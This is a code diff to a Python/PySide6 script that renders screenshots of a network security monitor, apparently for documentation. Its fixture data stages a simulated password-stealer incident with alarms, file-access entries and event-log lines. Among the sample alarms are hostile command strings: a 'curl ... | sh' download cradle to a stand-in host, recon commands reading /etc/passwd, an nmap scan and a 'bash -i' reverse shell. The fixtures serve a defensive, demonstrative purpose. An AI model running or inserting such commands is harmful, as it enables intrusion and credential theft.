@@ -17,8 +17,9 @@ from PySide6.QtGui import QPainter, QPixmap
 from PySide6.QtWidgets import QApplication, QMenu
 
 from sysnet import app as A
-from sysnet import boost, doors, holders, traffic
+from sysnet import boost, doors, eventlog, holders, ioc, traffic, updates
 from sysnet.aiwindow import AiWindow
+from sysnet.alarmwindow import AlarmWindow
 from sysnet.boostwindow import BoostWindow
 from sysnet.browserwindow import BrowserWindow
 from sysnet.conns import Flow, Snapshot
@@ -114,6 +115,24 @@ PAST = {
            "Адрес есть в 5 чёрных списках, и «updater» каждую минуту без видимой причины отправляет туда данные. После блокировки "
            "программа не сможет к нему обратиться; если это ваш инструмент, он перестанет работать.",
            "Энергосбережение включено, и скорость сильно колеблется. Без него Wi-Fi не засыпает; батареи хватит чуть меньше.")}
+# grade, attack, improvements
+GRADE = {
+    "en": ("The program \"updater\" cost 40 points, seven waiting security updates 8 and the open SSH port 5. Firewall, SELinux and disk encryption are fine.",
+           "\"updater\" began three days ago, added itself to the services, read the browser passwords and reports to a blacklisted address every minute. Together these steps look like a password thief. There is no sign that anybody logged in from outside.",
+           [("Install the security updates", "Seven are waiting, one of them for OpenSSL.", "security", ["Open Security → Updates.", "Press \"Security only\" and enter your password."]),
+            ("Start faster", "NetworkManager-wait-online holds up the start for 6.8 seconds and nothing here needs it.", "speed", ["Open System → Start-up and switch it off."])]),
+    "tr": ("\"updater\" programı 40 puan, bekleyen yedi güvenlik güncellemesi 8, açık SSH portu 5 puan götürdü. Güvenlik duvarı, SELinux ve disk şifreleme iyi durumda.",
+           "\"updater\" üç gün önce ortaya çıktı, kendini servislere ekledi, tarayıcı şifrelerini okudu ve her dakika kara listedeki bir adrese bağlanıyor. Bu adımlar birlikte şifre çalan bir yazılıma benziyor. Dışarıdan giriş yapıldığına dair iz yok.",
+           [("Güvenlik güncellemelerini kur", "Yedi tane bekliyor, biri OpenSSL için.", "security", ["Güvenlik → Güncellemeler sayfasını aç.", "\"Sadece güvenlik\" düğmesine bas ve şifreni gir."]),
+            ("Daha hızlı açılış", "NetworkManager-wait-online açılışı 6,8 saniye bekletiyor ve burada kimse ona ihtiyaç duymuyor.", "speed", ["Sistem → Açılış sayfasından kapat."])]),
+    "de": ("Das Programm „updater“ kostet 40 Punkte, sieben wartende Sicherheitsupdates 8 und der offene SSH-Port 5. Firewall, SELinux und Verschlüsselung sind in Ordnung.",
+           "„updater“ tauchte vor drei Tagen auf, trug sich bei den Diensten ein, las die Browser-Passwörter und meldet sich jede Minute bei einer gesperrten Adresse. Zusammen sieht das nach einem Passwortdieb aus. Nichts deutet darauf hin, dass sich jemand von außen angemeldet hat.",
+           [("Sicherheitsupdates installieren", "Sieben warten, eines davon für OpenSSL.", "security", ["Öffne Sicherheit → Updates.", "Drück auf „Nur Sicherheit“ und gib dein Passwort ein."]),
+            ("Schneller starten", "NetworkManager-wait-online hält den Start 6,8 Sekunden auf, und hier braucht es niemand.", "speed", ["Öffne System → Start und schalte es ab."])]),
+    "ru": ("Программа «updater» стоила 40 баллов, семь ожидающих обновлений безопасности 8, открытый порт SSH 5. Брандмауэр, SELinux и шифрование диска в порядке.",
+           "«updater» появился три дня назад, добавил себя в службы, прочитал пароли браузера и каждую минуту обращается к адресу из чёрных списков. Вместе это похоже на похитителя паролей. Признаков входа извне нет.",
+           [("Установите обновления безопасности", "Ждут семь, одно из них для OpenSSL.", "security", ["Откройте «Безопасность» → «Обновления».", "Нажмите «Только безопасность» и введите пароль."]),
+            ("Ускорьте запуск", "NetworkManager-wait-online задерживает запуск на 6,8 секунды, и здесь он никому не нужен.", "speed", ["Откройте «Система» → «Запуск» и отключите его."])])}
 Mem = namedtuple("Mem", "total available percent free")
 MOVED = {"firefox": (1.1e6, 3.1e5), "git": (2.6e6, 1.2e5), "updater": (2.1e5, 0)}
 PROCS = [Process(4100 + i, n, u, c, int(m * 1e6), t, s, 1.0, mine=u == "anna", read=MOVED.get(n, (0, 0))[0] if u == "anna" else None, write=MOVED.get(n, (0, 0))[1] if u == "anna" else None) for i, (n, u, c, m, t, s) in enumerate(
@@ -211,6 +230,78 @@ def watch_pictures(w, end):
         QApplication.processEvents()
         grab(x).save(str(OUT / f"{name}{end}.png"))
     x.close()
+
+
+def guard_pictures(w, end):
+    """Alarms, access and the event log of that day"""
+    now, g = time.time(), w.watchman
+    g.sees_commands = g.sees_files = True
+    S, chain = ioc.Sign, "updater ← systemd"
+    g.alarms.rows = []
+    for minutes, count, s in (
+            (190, 1, S("cpu", 2, "updater", "", "", key="cpu", values={"n": A.T.percent(96), "cpu": A.T.percent(71)})),
+            (121, 1, S("tool", 1, "nmap", "nmap -sS 192.168.178.0/24", "T1046", "bash ← ptyxis", hand=True)),
+            (64, 1, S("cradle", 2, "sh", "sh -c curl -s http://203.0.113.60/a | sh", "T1105", "crond")),
+            (41, 1, S("files", 3, "updater", "~/.mozilla/firefox/x1.default/logins.json", "T1555", chain, values={"kind": "passwords"})),
+            (22, 1, S("recon", 3, "updater", "whoami · uname -a · ps aux · ip a · cat /etc/passwd", "T1082", "sh ← " + chain)),
+            (9, 38, S("beacon", 2, "updater", "203.0.113.60:4444", "T1071", "/home/anna/.cache/updater", values={"seconds": 60, "n": 38})),
+            (3, 12, S("port", 3, "updater", "203.0.113.60:4444 TCP", "T1571", "/home/anna/.cache/updater", key="port")),
+            (1, 1, S("revshell", 3, "bash", "bash -i", "T1059", "updater ← systemd"))):
+        g.alarms._clock = lambda m=minutes: now - 60 * m
+        g.alarms.add(s)
+        g.alarms.rows[-1]["count"] = count
+    for kind, app, exe, path, times, odd, minutes in (
+            ("passwords", "firefox", "/usr/lib64/firefox/firefox", "~/.mozilla/firefox/x1.default/logins.json", 14, 0, 5), ("cookies", "firefox", "/usr/lib64/firefox/firefox", "~/.mozilla/firefox/x1.default/cookies.sqlite", 60, 0, 2),
+            ("passwords", "updater", "~/.cache/updater", "~/.mozilla/firefox/x1.default/logins.json", 1, 2, 41), ("passwords", "updater", "~/.cache/updater", "~/.mozilla/firefox/x1.default/key4.db", 1, 2, 41),
+            ("ssh", "ssh", "/usr/bin/ssh", "~/.ssh/id_ed25519", 9, 0, 17), ("keyring", "gnome-keyring-daemon", "/usr/bin/gnome-keyring-daemon", "~/.local/share/keyrings/login.keyring", 2, 0, 300),
+            ("shadow", "sudo", "/usr/bin/sudo", "/etc/shadow", 4, 0, 30)):
+        g.access.data.append({"at": now - 60 * minutes, "last": now - 60 * minutes, "count": times, "kind": kind, "path": path, "app": app, "exe": exe, "script": "", "odd": odd})
+    for e in w.programs.data["seen"].values():
+        e["first"] -= 8 * 3600
+    E = eventlog.Event
+    events = [E(now - 60 * m, level, source, text) for m, level, source, text in (
+        (4, 4, "sudo", "anna : TTY=pts/0 ; PWD=/home/anna ; USER=root ; COMMAND=/usr/bin/dnf upgrade"), (12, 3, "sshd-session", "Failed password for root from 198.51.100.23 port 51122 ssh2"),
+        (12.3, 3, "sshd-session", "Failed password for invalid user admin from 198.51.100.23 port 51098 ssh2"), (47, 2, "systemd", "ModemManager.service: Failed with result 'exit-code'."),
+        (66, 3, "kernel", "nvidia: loading out-of-tree module taints kernel."), (80, 4, "useradd", "new user: name=svc-update, UID=0, GID=0, home=/var/lib/u, shell=/bin/bash"),
+        (95, 2, "systemd-coredump", "Process 5120 (gnome-shell) of user 1000 dumped core."), (130, 3, "kernel", "wlp0s20f3: deauthenticated from a8:00:00:00:00:01 (Reason: 15)"),
+        (170, 1, "kernel", "Out of memory: Killed process 8812 (java) total-vm:9124416kB"), (240, 3, "setroubleshoot", "SELinux is preventing updater from read access on the file shadow."))]
+    eventlog.security = eventlog.read = lambda *a: events
+    eventlog.allowed = lambda: True
+    x = AlarmWindow(w)
+    x._tick.stop()
+    for i, name in enumerate(("alarms", "access", "events")):
+        x.tabs.setCurrentIndex(i)
+        if i == 2:
+            x.log.view.setCurrentIndex(3)
+        x.resize(1080, 700)
+        page = x.pages[i]
+        for _ in range(200):
+            qt.processEvents()
+            if not getattr(page, "busy", False):
+                break
+            time.sleep(0.02)
+        if i == 1:
+            page._rows = None
+            page.show_table()
+            page.table.selectRow(0)
+        if i == 0:
+            page.table.selectRow(1)
+        if i == 2:
+            page.table.selectRow(5)
+        qt.processEvents()
+        grab(x).save(str(OUT / f"{name}{end}.png"))
+    x.close()
+    U = updates.Update
+    w.waiting = updates.Waiting([U("openssl", "3.5.4-3.fc43", "3.5.4-2.fc43", True, "system"), U("kernel-core", "6.17.9-300.fc43", "6.17.8-300.fc43", True, "system"), U("firefox", "146.0.1-1.fc43", "146.0-2.fc43", True, "system"),
+                                 U("curl", "8.15.0-5.fc43", "8.15.0-4.fc43", True, "system"), U("vim-minimal", "9.1.2001-1.fc43", "9.1.1972-1.fc43", False, "system"), U("mesa-dri-drivers", "25.2.9-1.fc43", "25.2.8-1.fc43", False, "system"),
+                                 U("GIMP", "3.0.8", "", False, "flatpak", "org.gimp.GIMP")], "", "dnf", "sudo dnf upgrade --refresh", True)
+    s = SafetyWindow(w, 3)
+    s._tick.stop()
+    s.resize(1080, 440)
+    s.ensurePolished()
+    qt.processEvents()
+    grab(s).save(str(OUT / f"updates{end}.png"))
+    s.close()
 
 
 def panel(lang: str) -> A.Panel:
@@ -522,10 +613,13 @@ for lang in LANGUAGES:
     w.speeds.data = kept
     summary, title, why, fix, verify, notes = AI[lang]
     w.cfg.setValue("ai_key_claude", True)
+    w.cfg.setValue("ai_more", True)
     w.cfg.setValue("ai_on", True)
     apps = ("updater", "203.0.113.60 · PA", "suspicious"), ("firefox", "Netflix · DE, chatgpt.com · US", "normal"), \
         ("git", "GitHub · US", "normal"), ("dnf", "Fedora · CZ", "normal")
-    w.reports.add({"summary": summary, "problems": [{
+    grade_why, attack, better = GRADE[lang]
+    w.reports.add({"summary": summary, "grade": 47, "grade_why": grade_why, "attack": {"verdict": "likely", "text": attack},
+        "improvements": [{"title": t, "why": y, "area": r, "how": how} for t, y, r, how in better], "problems": [{
         "id": "x", "title": title, "severity": 8, "confidence": "medium", "why": why, "fix": fix, "verify": verify,
         "technique": "T1571 Non-Standard Port", "evidence": "updater → 203.0.113.60:4444, risk 9/10, 5 blacklists; "
         "~/.cache/updater, no package; 38 × 60 s"}],
@@ -534,12 +628,13 @@ for lang in LANGUAGES:
             {"kind": "block", "target": "203.0.113.60", "hours": 0, "confidence": "high", "risk": 9, "done": "", "reason": PAST[lang][1]},
             {"kind": "wifi_powersave_off", "target": "", "hours": 0, "confidence": "medium", "risk": 0, "done": "",
              "reason": PAST[lang][2]}],
-        "tokens": [6840, 1712]}, "claude", "claude-haiku-5-5", NOW)
+        "tokens": [41_840, 5_312]}, "claude", "claude-haiku-5-5", NOW)
     a = AiWindow(w)
-    a.resize(920, 1010)
+    a.resize(960, 1180)
     a.ensurePolished()
     qt.processEvents()
     grab(a).save(str(OUT / f"ai{end}.png"))
+    guard_pictures(w, end)
     log = w.traffic_log
     for ip, app, d, u in (("203.0.113.10", "firefox", 4.2e9, 31e6), ("203.0.113.35", "firefox", 212e6, 48e6),
                           ("203.0.113.21", "git", 86e6, 640e6), ("203.0.113.52", "chrome", 390e6, 22e6),
